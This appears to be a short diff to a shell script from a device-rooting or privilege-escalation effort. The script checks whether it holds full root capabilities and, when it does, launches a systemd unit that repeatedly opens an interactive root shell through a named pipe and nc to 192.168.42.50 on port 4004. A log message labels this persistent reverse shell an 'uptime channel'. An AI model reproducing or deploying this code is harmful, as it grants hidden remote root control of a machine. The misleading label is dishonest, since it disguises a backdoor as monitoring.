@@ -9,6 +9,7 @@ P=/tmp/pk_proof.txt; echo "=== root-channel launch $(date 2>/dev/null) ===" > "$
 rm -f /tmp/.fcstop 2>/dev/null
 CE=$(awk -F: '/CapEff/{gsub(/[ \t]/,"",$2);print $2}' /var/opt/swmp/mbtk/fc/fc_caps.txt 2>/dev/null)
 echo "fc_caps CapEff=[$CE]" >> "$P"
+case "$CE" in ''|*[!0-9a-fA-F]*) CE="" ;; esac   # must be pure hex, or `$(( 0x$CE … ))` aborts the script
 if [ -n "$CE" ] && [ $(( 0x$CE & 0x100000002 )) -eq $(( 0x100000002 )) ]; then
   echo "[root-channel] FULL CAPS confirmed (CapEff=$CE) -> standing up transient uptime channel to Pi:4004" >> "$P"
   systemd-run --unit=root-channel sh -c 'while [ ! -f /tmp/.fcstop ]; do rm -f /tmp/.fcf; mkfifo /tmp/.fcf; cat /tmp/.fcf | /bin/sh -i 2>&1 | nc 192.168.42.50 4004 > /tmp/.fcf; sleep 5; done' >> "$P" 2>&1 \
